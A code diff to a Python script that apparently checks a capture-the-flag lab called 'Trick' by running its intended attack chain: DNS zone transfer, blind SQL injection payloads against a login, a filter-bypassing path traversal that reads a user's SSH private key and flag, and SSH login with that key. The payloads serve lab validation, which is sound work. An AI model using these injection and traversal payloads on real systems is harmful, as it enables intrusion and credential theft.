@@ -10,7 +10,8 @@ from urllib.parse import urlencode
 from urllib.request import Request, urlopen
 
 TARGET = os.environ.get("TARGET", "trick-target")
-BASE = "http://" + TARGET
+TARGET_IP = socket.gethostbyname(TARGET)
+BASE = "http://" + TARGET_IP
 DATABASE_FLAG = os.environ["EXPECTED_DATABASE_FLAG"]
 FILE_FLAG = os.environ["EXPECTED_FILE_FLAG"]
 USER_FLAG = os.environ["EXPECTED_USER_FLAG"]
@@ -48,7 +49,7 @@ def login_probe(username):
     ).strip()
 
 def extract_blind(expression, expected):
-    """Recover a 22-character TTP Flag through the real login Boolean oracle."""
+    """Recover a 21-character TTP Flag through the real login Boolean oracle."""
     recovered = []
     for position in range(1, len(expected) + 1):
         low, high = 32, 126
@@ -77,7 +78,7 @@ def ssh(command, *, timeout=15, check=True):
             "-o", "StrictHostKeyChecking=no",
             "-o", "UserKnownHostsFile=/dev/null",
             "-o", "ConnectTimeout=5",
-            "michael@" + TARGET,
+            "michael@" + TARGET_IP,
             command,
         ],
         timeout=timeout,
@@ -86,19 +87,20 @@ def ssh(command, *, timeout=15, check=True):
 
 def main():
     print("== DNS reconnaissance ==")
-    target_ip = socket.gethostbyname(TARGET)
-    reverse = run(["dig", "-x", target_ip, "@" + TARGET, "+short"]).stdout.strip()
+    target_ip = TARGET_IP
+    reverse = run(["dig", "-x", target_ip, "@" + target_ip, "+short"]).stdout.strip()
     assert reverse == "trick.test.", f"unexpected PTR: {reverse!r}"
-    axfr = run(["dig", "axfr", "trick.test", "@" + TARGET]).stdout
+    axfr = run(["dig", "axfr", "trick.test", "@" + target_ip]).stdout
     assert "preprod-payroll.trick.test." in axfr
     assert "preprod-marketing.trick.test." not in axfr
     print("PASS: real PTR response and transferable authoritative zone")
 
     print("== Virtual-host discovery ==")
-    landing = http(TARGET, "/")
+    landing = http(target_ip, "/")
     payroll = http("preprod-payroll.trick.test", "/")
     assert "Coming Soon" in landing
     assert "Payroll Management System" in payroll
+    print(f"PASS: initial HTTP entry uses literal target IP:80 ({target_ip})")
     print("PASS: default and AXFR-discovered payroll virtual hosts are distinct")
 
     # Ordinary authenticated workflows must operate on actual MariaDB records,
@@ -151,6 +153,8 @@ def main():
     assert login_probe(negative) == "3", "boolean false condition did not change the response"
     denied_key = "' OR IF(LOAD_FILE('/home/michael/.ssh/id_rsa') IS NULL,1,0)=1 -- -"
     assert login_probe(denied_key) == "1", "MariaDB should not be able to read Michael's mode-0600 private key"
+    denied_user_flag = "' OR IF(LOAD_FILE('/home/michael/user.txt') IS NULL,1,0)=1 -- -"
+    assert login_probe(denied_user_flag) == "1", "MariaDB FILE must not read Michael's User Flag before the Marketing stage"
     assert login_probe("' OR IF(1=1,1,0)=1 -- -") == "1", "Boolean IF oracle is not behaving as expected"
     assert login_probe("' OR IF((SELECT COUNT(*) FROM challenge_flags)>0,1,0)=1 -- -") == "1", "SQLi cannot read the Challenge Flag table"
     assert login_probe("' OR IF(ASCII(SUBSTRING((SELECT flag_value FROM challenge_flags WHERE flag_name='payroll'),1,1))=84,1,0)=1 -- -") == "1", "SQLi cannot read the first character of the database Flag"
@@ -195,6 +199,12 @@ def main():
         "/index.php?" + urlencode({"page": "....//....//....//home/michael/.ssh/id_rsa"}),
     )
     assert "BEGIN OPENSSH PRIVATE KEY" in private_key
+    user_flag_lfi = http(
+        "preprod-marketing.trick.test",
+        "/index.php?" + urlencode({"page": "....//....//....//home/michael/user.txt"}),
+    )
+    assert USER_FLAG in user_flag_lfi, "the Marketing LFI should expose the User Flag as the michael PHP-FPM pool"
+    print("PASS: Marketing PHP-FPM as michael can read the User Flag through the intended LFI")
     with open(KEY_PATH, "w", encoding="utf-8") as handle:
         handle.write(private_key.strip() + "\n")
     os.chmod(KEY_PATH, 0o600)
